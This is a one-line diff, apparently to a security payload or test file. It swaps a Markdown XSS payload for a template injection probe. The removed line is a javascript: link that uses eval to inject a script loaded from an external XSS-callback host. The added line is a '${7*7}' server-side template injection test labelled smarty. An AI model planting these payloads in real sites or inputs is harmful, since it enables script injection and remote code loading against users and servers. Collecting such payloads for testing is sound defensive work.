@@ -1,1 +1,1 @@
-[XSS](javascript:eval('var a=document.createElement(\'script\');a.src=\'https://infinical.xss.ht\';document.body.appendChild(a)'))
+[XSS](smarty=Hello ${7*7})
